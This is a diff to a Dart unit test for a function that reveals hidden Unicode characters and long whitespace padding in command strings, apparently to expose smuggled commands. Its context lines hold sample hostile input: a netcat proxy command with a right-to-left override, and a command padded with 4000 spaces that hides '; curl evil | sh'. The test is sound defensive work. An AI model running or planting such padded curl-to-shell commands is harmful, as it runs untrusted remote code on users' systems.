@@ -28,6 +28,10 @@ void main() {
     expect(revealCommand('nc %h \u202Eevil\u202C'), 'nc %h ⟨U+202E⟩evil⟨U+202C⟩');
     expect(revealCommand('a\u200Bb\u001Bc\u{E0041}'), 'a⟨U+200B⟩b⟨U+001B⟩c⟨U+E0041⟩');
     expect(
+      revealCommand('a\u2800b\uFFF9c\u3164d\u2028e\r'),
+      'a⟨U+2800⟩b⟨U+FFF9⟩c⟨U+3164⟩d⟨U+2028⟩e⟨U+000D⟩',
+    );
+    expect(
       revealCommand('nc %h %p${' ' * 4000}; curl evil | sh'),
       'nc %h %p ⟨␣×4000⟩ ; curl evil | sh',
     );
